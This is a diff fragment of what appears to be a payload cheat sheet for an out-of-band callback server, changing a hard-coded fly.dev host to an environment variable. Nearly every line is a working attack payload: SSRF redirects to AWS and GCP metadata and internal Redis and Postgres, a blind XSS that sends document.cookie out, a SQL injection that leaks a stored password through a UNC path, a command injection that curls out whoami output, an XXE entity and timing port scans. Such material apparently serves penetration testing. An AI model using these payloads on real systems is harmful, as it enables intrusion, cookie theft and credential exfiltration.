-https://mudhaxk-oob.fly.dev/mudhaxk/<target>-aws?to=http://169.254.169.254/latest/meta-data/
-https://mudhaxk-oob.fly.dev/mudhaxk/<target>-gcp?to=http://metadata.google.internal/
+${OOB_BASE_URL}/mudhaxk/<target>-aws?to=http://169.254.169.254/latest/meta-data/
+${OOB_BASE_URL}/mudhaxk/<target>-gcp?to=http://metadata.google.internal/
 # Probe internal services
-https://mudhaxk-oob.fly.dev/mudhaxk/<target>-redis?to=http://localhost:6379
-https://mudhaxk-oob.fly.dev/mudhaxk/<target>-pg?to=http://localhost:5432
+${OOB_BASE_URL}/mudhaxk/<target>-redis?to=http://localhost:6379
+${OOB_BASE_URL}/mudhaxk/<target>-pg?to=http://localhost:5432
 # 307 (POST-preserving redirect)
-https://mudhaxk-oob.fly.dev/mudhaxk/<target>-307?to=http://internal:3000/api&code=307
+${OOB_BASE_URL}/mudhaxk/<target>-307?to=http://internal:3000/api&code=307
 ```
 
 ### Blind XSS
 ```
-<img src="https://mudhaxk-oob.fly.dev/mudhaxk/<target>-xss">
-"><svg/onload=fetch("https://mudhaxk-oob.fly.dev/mudhaxk/<target>-xss?"+document.cookie)>
+<img src="${OOB_BASE_URL}/mudhaxk/<target>-xss">
+"><svg/onload=fetch("${OOB_BASE_URL}/mudhaxk/<target>-xss?"+document.cookie)>
 ```
 
 ### OOB exfil (SQLi, CMDi, XXE)
 ```
 # SQLi OOB — MySQL UNC path
-'||(SELECT load_file(CONCAT('\\\\',(SELECT password FROM users LIMIT 1),'.mudhaxk-oob.fly.dev\\mudhaxk\\<target>')))+'
+'||(SELECT load_file(CONCAT('\\\\',(SELECT password FROM users LIMIT 1),'.${OOB_DOMAIN}\\mudhaxk\\<target>')))+'
 # CMDi
-; curl https://mudhaxk-oob.fly.dev/mudhaxk/<target>?$(whoami|base64)
+; curl ${OOB_BASE_URL}/mudhaxk/<target>?$(whoami|base64)
 # XXE
-<!ENTITY % xxe SYSTEM "https://mudhaxk-oob.fly.dev/mudhaxk/<target>-xxe"> %xxe;
+<!ENTITY % xxe SYSTEM "${OOB_BASE_URL}/mudhaxk/<target>-xxe"> %xxe;
 ```
 
 ### Timing port scan
 ```
-https://mudhaxk-oob.fly.dev/mudhaxk/<target>-t22?to=http://localhost:22
-https://mudhaxk-oob.fly.dev/mudhaxk/<target>-t80?to=http://localhost:80
+${OOB_BASE_URL}/mudhaxk/<target>-t22?to=http://localhost:22
+${OOB_BASE_URL}/mudhaxk/<target>-t80?to=http://localhost:80
 ```
 
-- Dashboard: `https://mudhaxk-oob.fly.dev/dashboard`
-- API: `curl https://mudhaxk-oob.fly.dev/api/interactions?namespace=mudhaxk`
-- Fresh ID: `curl https://mudhaxk-oob.fly.dev/new`
+- Dashboard: `${OOB_BASE_URL}/dashboard`
+- API: `curl ${OOB_BASE_URL}/api/interactions?namespace=mudhaxk`
+- Fresh ID: `curl ${OOB_BASE_URL}/new`
